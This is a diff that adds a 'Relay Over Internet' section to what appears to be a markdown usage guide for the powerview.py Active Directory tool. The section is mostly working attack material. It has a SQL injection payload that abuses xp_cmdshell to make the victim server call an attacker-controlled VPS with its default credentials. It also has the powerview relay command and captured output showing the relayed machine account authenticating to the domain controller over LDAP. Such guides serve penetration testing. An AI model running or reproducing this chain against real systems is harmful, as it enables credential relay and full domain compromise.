@@ -1,6 +1,7 @@
 ### Table Of Content
 
 1. [Resource-based constrained (RBCD)](#resource-based-constrained-rbcd)
+2. [Relay Over Internet](#relay-over-internet)
 
 ### Resource-based constrained (RBCD)
 
@@ -78,3 +79,42 @@ nt authority\system
 
 **References**
 - https://www.thehacker.recipes/a-d/movement/kerberos/delegations/rbcd
+
+### Relay Over Internet
+
+**Scenario:** You have identified a SQL injection vulnerability in a web application. By using `--relay` feature, you are able to receive the computer hash account and relay it back to domain controller (DC). Thus, connected to the `powerview.py` and can proceed to fully compromise the machine using [RBCD](#resource-based-constrained-rbcd) technique.
+
+**Conditions:**
+
+* Target computer must have internet
+* Assumed you have other tunnels to forward connections (e.g SOCKS,SSF,Neo-reGeorg,...)
+* Target computer must be domain-joined
+
+Run powerview in the attacker machine with defined the `--relay`, `--relay-host` and `--relay-port`.
+
+```cs
+└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-host 0.0.0.0 --relay-port 80 --use-ldap
+```
+
+Exploit the SQL Injection and ensure to include `-UseDefaultCredentials`.
+
+```cs
+1');EXEC xp_cmdshell "powershell.exe -c iwr -UseDefaultCredentials http://<VPS_IP>/abc";--
+```
+
+The result, we are able to authenticate to `DC`
+
+```cs
+└─# proxychains4 -q powerview 10.10.10.10 --relay --relay-port 80 --use-ldap
+[2024-02-03 04:09:02] Setting up HTTP Server on port 80
+[2024-02-03 04:09:19] HTTPD(81): Client requested path: /abc
+[2024-02-03 04:09:19] HTTPD(81): Client requested path: /abc
+[2024-02-03 04:09:19] HTTPD(81): Connection from 127.0.0.1 controlled, attacking target ldap://10.10.10.10
+[2024-02-03 04:09:20] HTTPD(81): Client requested path: /abc
+[2024-02-03 04:09:22] HTTPD(81): Authenticating against ldap://10.10.10.10 as DOMAIN/SQL03$ SUCCEED
+(LDAP)-[10.10.10.10]-[DOMAIN\SQL03$]
+PV >
+```
+
+**References**
+- https://twitter.com/M4yFly/status/1745581076846690811
